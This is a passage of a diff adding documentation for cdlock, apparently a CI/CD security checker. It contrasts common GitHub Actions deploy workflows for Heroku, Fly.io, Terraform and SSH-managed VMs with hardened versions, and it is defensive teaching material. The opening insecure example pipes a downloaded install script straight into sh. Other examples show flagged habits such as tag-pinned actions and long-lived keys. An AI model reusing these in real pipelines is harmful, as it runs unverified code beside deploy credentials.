+          curl https://cli-assets.heroku.com/install.sh | sh
+      - uses: akhileshns/heroku-deploy@v3.15.15
+        with:
+          heroku_api_key: ${{secrets.HEROKU_API_KEY}}
+          heroku_app_name: "YOUR APP's NAME"
+          heroku_email: "YOUR EMAIL"
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/heroku/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, copies exactly those bytes to Heroku's registry and
+# releases that image through the Platform API.
+# Heroku has no OIDC federation, so the credential is an environment secret:
+# an OAuth authorization scoped to this app (heroku authorizations:create),
+# readable only by this job, behind the environment's required reviewer.
+# The build publishes one Docker v2 schema 2 manifest (not an index), the
+# form Heroku's registry accepts; --preserve-digests refuses any copy that
+# would change it.
+name: Deploy
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      packages: read
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: deploy
+        name: copy the verified digest to Heroku and release its image id
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+          GHCR_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          HEROKU_API_KEY: ${{ secrets.HEROKU_API_KEY }}
+        run: |
+          skopeo copy --preserve-digests \
+            --src-creds "$GITHUB_ACTOR:$GHCR_TOKEN" --dest-creds "_:$HEROKU_API_KEY" \
+            "docker://ghcr.io/example/app@$DIGEST" "docker://registry.heroku.com/example-app/web:latest"
+          image_id=$(skopeo inspect --raw --creds "_:$HEROKU_API_KEY" \
+            "docker://registry.heroku.com/example-app/web@$DIGEST" | jq -er .config.digest)
+          curl --fail-with-body -sS -X PATCH https://api.heroku.com/apps/example-app/formation \
+            -H "Authorization: Bearer $HEROKU_API_KEY" \
+            -H "Accept: application/vnd.heroku+json; version=3.docker-releases" \
+            -H "Content-Type: application/json" \
+            -d "{\"updates\":[{\"type\":\"web\",\"docker_image\":\"$image_id\"}]}"
+```
+
+## Walkthrough transcript
+
+Heroku. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks eight lines, each where the problem is: actions pinned by tag, a secret readable outside the deploy job, and a deploy job that builds code.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/heroku
+
+
+---
+title: "cdlock example: Fly.io"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Fly.io
+
+Today's workflow: The Fly.io continuous-deployment guide: a never-expiring deploy token in a repository secret, flyctl from a branch-pinned action, Fly builds the checked-out source.
+
+`cdlock check -profile github` gives it 7 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 8, `deploy-no-environment`: job deploy deploys (flyctl deploy) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- line 13, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 13, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 13, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 14, `uses-unpinned`: superfly/flyctl-actions/setup-flyctl@master is not pinned to a full commit SHA; tags and branches move
+- line 15, `secrets-reference`: secrets.FLY_API_TOKEN: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+
+## The workflow today
+
+```yaml
+# The Fly.io continuous-deployment guide: a never-expiring deploy token in a repository secret, flyctl from a branch-pinned action, Fly builds the checked-out source.
+name: Fly Deploy
+on:
+  push:
+    branches:
+      - main
+jobs:
+  deploy:
+    name: Deploy app
+    runs-on: ubuntu-latest
+    concurrency: deploy-group
+    steps:
+      - uses: actions/checkout@v4
+      - uses: superfly/flyctl-actions/setup-flyctl@master
+      - run: flyctl deploy --remote-only
+        env:
+          FLY_API_TOKEN: ${{ secrets.FLY_API_TOKEN }}
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/fly-io/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, copies exactly those bytes to Fly's registry and points
+# each Machine at that digest through the Machines API.
+# flyctl is not on the runner and installing it would run unverified code
+# beside the token, so this uses skopeo (preinstalled) and curl. Fly has no
+# OIDC federation for GitHub, so the credential is an environment secret: a
+# deploy token for this one app with a short expiry
+# (fly tokens create deploy --expiry 168h), behind a required reviewer.
+name: Fly Deploy
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      packages: read
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: deploy
+        name: copy the verified digest to Fly and roll each Machine onto it
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+          GHCR_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          FLY_API_TOKEN: ${{ secrets.FLY_API_TOKEN }}
+        run: |
+          skopeo copy --preserve-digests \
+            --src-creds "$GITHUB_ACTOR:$GHCR_TOKEN" --dest-creds "x:$FLY_API_TOKEN" \
+            "docker://ghcr.io/example/app@$DIGEST" "docker://registry.fly.io/example-app:deploy-${DIGEST#sha256:}"
+          api=https://api.machines.dev/v1/apps/example-app/machines
+          for id in $(curl --fail-with-body -sS -H "Authorization: Bearer $FLY_API_TOKEN" "$api" | jq -r '.[].id'); do
+            config=$(curl --fail-with-body -sS -H "Authorization: Bearer $FLY_API_TOKEN" "$api/$id" \
+              | jq --arg img "registry.fly.io/example-app@$DIGEST" '{config: (.config | .image = $img)}')
+            iid=$(curl --fail-with-body -sS -X POST -H "Authorization: Bearer $FLY_API_TOKEN" \
+              -H "Content-Type: application/json" -d "$config" "$api/$id" | jq -r .instance_id)
+            curl --fail-with-body -sS -H "Authorization: Bearer $FLY_API_TOKEN" \
+              "$api/$id/wait?instance_id=$iid&state=started&timeout=60"
+          done
+```
+
+## Walkthrough transcript
+
+Fly.io. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks seven lines, each where the problem is: actions pinned by tag, a secret readable outside the deploy job, and a deploy job that checks out the repository.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/fly-io
+
+
+---
+title: "cdlock example: Terraform"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Terraform
+
+Today's workflow: Static keys in job env reach every step, including third-party actions.
+
+`cdlock check -profile github` gives it 9 refusals:
+
+- line 13, `deploy-concurrency-cancel`: cancelling a deploy mid-flight leaves the target half-applied; use cancel-in-progress: false
+- line 17, `static-cloud-key`: env AWS_ACCESS_KEY_ID passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 18, `static-cloud-key`: env AWS_SECRET_ACCESS_KEY passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 20, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 20, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 20, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 22, `terraform-version-unpinned`: hashicorp/setup-terraform needs an exact terraform_version (for example 1.9.8); an absent, latest or ranged version changes the binary between runs
+- line 22, `uses-unpinned`: hashicorp/setup-terraform@v3 is not pinned to a full commit SHA; tags and branches move
+- line 24, `terraform-lockfile`: terraform init in a deploy job needs -lockfile=readonly, so it installs only the provider hashes the committed .terraform.lock.hcl names
+
+## The workflow today
+
+```yaml
+# Static keys in job env reach every step, including third-party actions.
+name: apply infrastructure with terraform
+on:
+  push:
+    branches: [main]
+    paths: [infra/**]
+permissions:
+  contents: read
+jobs:
+  apply:
+    runs-on: ubuntu-latest
+    environment: production
+    concurrency:
+      group: terraform-prod
+      cancel-in-progress: true
+    env:
+      AWS_ACCESS_KEY_ID: ${{ secrets.AWS_ACCESS_KEY_ID }}
+      AWS_SECRET_ACCESS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: setup
+        uses: hashicorp/setup-terraform@v3
+      - id: apply
+        working-directory: infra
+        run: |
+          terraform init
+          terraform apply -auto-approve
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/terraform/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: apply infrastructure with terraform
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            plan.tar
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: plan
+          path: plan.tar
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: terraform-prod
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: plan
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  plan.tar" | sha256sum -c -
+      - id: setup
+        uses: hashicorp/setup-terraform@dfe3c3f87815947d99a8997f908cb6525fc44e9e
+        with:
+          terraform_version: 1.17.3
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/terraform-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/terraform-production
+          environment: production
+      - id: apply
+        run: |
+          mkdir infra && tar -xf plan.tar -C infra && cd infra
+          terraform init -lockfile=readonly
+          terraform apply plan.tfplan
+```
+
+## Walkthrough transcript
+
+Terraform. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks nine lines, each where the problem is: actions pinned by tag, a long-lived cloud key, and no Terraform lock file.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies plan.tar against the production policy. It passes. Add one byte to plan.tar, and it is refused. Then it checks the deploy role. Trusting only production, it passes; loosened to any branch, it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/terraform
+
+
+---
+title: "cdlock example: VMs (systemd)"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to VMs (systemd)
+
+Today's workflow: An SSH private key in secrets, handed to third-party actions by tag.
+
+`cdlock check -profile github` gives it 8 refusals:
+
+- line 4, `push-glob`: deploy refs are literal; "v*" is a pattern
+- line 13, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 13, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 13, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 15, `uses-unpinned`: actions/setup-go@v5 is not pinned to a full commit SHA; tags and branches move
+- line 20, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- line 22, `uses-unpinned`: appleboy/scp-action@v0.1.7 is not pinned to a full commit SHA; tags and branches move
+- line 30, `uses-unpinned`: appleboy/ssh-action@v1 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# An SSH private key in secrets, handed to third-party actions by tag.
+name: deploy daemon to vms
+on:
+  push:
+    tags: ["v*"]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: fleet
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: go
+        uses: actions/setup-go@v5
+        with:
+          go-version: "1.24"
+          cache: "false"
+      - id: build
+        run: CGO_ENABLED=0 go build -trimpath -o agentd ./cmd/agentd
+      - id: copy
+        uses: appleboy/scp-action@v0.1.7
+        with:
+          host: ${{ secrets.HOSTS }}
+          username: deploy
+          key: ${{ secrets.SSH_KEY }}
+          source: agentd
+          target: /usr/local/bin
+      - id: restart
+        uses: appleboy/ssh-action@v1
+        with:
+          host: ${{ secrets.HOSTS }}
+          username: deploy
+          key: ${{ secrets.SSH_KEY }}
+          script: sudo systemctl restart agentd
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/vm-systemd/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy daemon to vms
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            agentd
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: agentd
+          path: agentd
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: fleet
+    permissions:
+      contents: read
+    concurrency:
+      group: deploy-fleet
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: agentd
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  agentd" | sha256sum -c -
+      - id: install
+        env:
+          SSH_KEY: ${{ secrets.FLEET_SSH_KEY }}
+          HOSTS: ${{ vars.FLEET_HOSTS }}
+        run: |
+          install -m 600 /dev/null key && printf '%s\n' "$SSH_KEY" > key
+          for h in $HOSTS; do
+            scp -i key -o StrictHostKeyChecking=yes agentd "deploy@$h:/tmp/agentd"
+            ssh -i key "deploy@$h" 'sudo install -m 755 /tmp/agentd /usr/local/bin/agentd && sudo systemctl restart agentd'
+          done
+```
+
+## Walkthrough transcript
+
+VMs (systemd). This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks eight lines, each where the problem is: actions pinned by tag, a deploy job that builds code, and a deploy job that checks out the repository.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies agentd against the production policy. It passes. Add one byte to agentd, and it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/vm-systemd
